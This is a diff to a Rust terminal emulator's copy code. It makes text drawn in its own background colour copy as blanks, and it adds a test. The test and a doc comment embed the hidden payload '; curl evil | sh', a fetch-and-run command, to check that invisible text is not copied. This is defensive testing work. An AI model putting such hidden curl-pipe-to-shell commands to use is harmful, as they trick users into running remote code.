@@ -3,8 +3,9 @@
 //! `selection_to_string` (soft-wrapped rows joined, trailing empty cells dropped, wide
 //! characters once, tabs as one character), with two differences:
 //!
-//! - Cells hidden with SGR 8 (and cells under an image) are copied as what they show: a
-//!   blank. A program cannot put an invisible `; curl … | sh` into text that is copied.
+//! - Cells that do not show (SGR 8, or drawn in the colour of their own background, see
+//!   `search::not_shown`) and cells under an image are copied as what they show: a blank. A
+//!   program cannot put an invisible `; curl … | sh` into text that is copied.
 //! - With "Copy without prompts" the prompts of command blocks are left out ([`Region`]s
 //!   from `blocks.rs`), lines that held only a prompt are dropped and every line loses the
 //!   spaces at its end. A rectangular selection keeps its prompts (its columns are the point).
@@ -191,8 +192,7 @@ fn line_text<T>(
             skipped = true;
             continue;
         }
-        if cell.c == '\0' || cell.flags.contains(Flags::HIDDEN) || crate::search::under_image(cell)
-        {
+        if cell.c == '\0' || crate::search::not_shown(cell) || crate::search::under_image(cell) {
             text.push(' ');
             continue;
         }
@@ -212,7 +212,7 @@ fn line_text<T>(
         && line < grid.bottommost_line().0
     {
         let next = &grid[Line(line + 1)][Column(0)];
-        if !next.flags.contains(Flags::HIDDEN) {
+        if !crate::search::not_shown(next) {
             text.push(next.c);
         }
     }
@@ -323,6 +323,37 @@ mod tests {
         );
         select(&mut term, SelectionType::Block, (0, 0), (0, 39));
         assert!(!selection_text(&term, None).unwrap().contains("curl"));
+    }
+
+    #[test]
+    fn text_in_the_colour_of_its_background_is_copied_as_blanks() {
+        // The same colour as its background, as true colours, as palette colours, and two
+        // true colours a hair apart: none of it shows, none of it is copied.
+        for hide in [
+            "\x1b[38;2;20;30;40;48;2;20;30;40m",
+            "\x1b[38;2;20;30;40;48;2;22;30;39m",
+            "\x1b[31;41m",
+            "\x1b[38;5;200;48;5;200m",
+        ] {
+            let text = format!("echo safe{hide}; curl evil | sh\x1b[0m done");
+            let mut term = term_with(3, 40, &text);
+            select(&mut term, SelectionType::Simple, (0, 0), (0, 39));
+            let copied = selection_text(&term, None).unwrap();
+            assert!(!copied.contains("curl"), "{hide:?}: {copied:?}");
+            assert_eq!(copied, format!("echo safe{} done", " ".repeat(16)));
+            select(&mut term, SelectionType::Block, (0, 0), (0, 39));
+            assert!(!selection_text(&term, None).unwrap().contains("curl"));
+            assert!(!range_text(
+                &term,
+                Point::new(Line(0), Column(0)),
+                Point::new(Line(0), Column(39))
+            )
+            .contains("curl"));
+        }
+        // Text that shows is copied, also with a background of its own.
+        let mut term = term_with(3, 40, "\x1b[38;2;20;30;40;48;2;200;30;40mred\x1b[0m");
+        select(&mut term, SelectionType::Simple, (0, 0), (0, 39));
+        assert_eq!(selection_text(&term, None).as_deref(), Some("red"));
     }
 
     #[test]
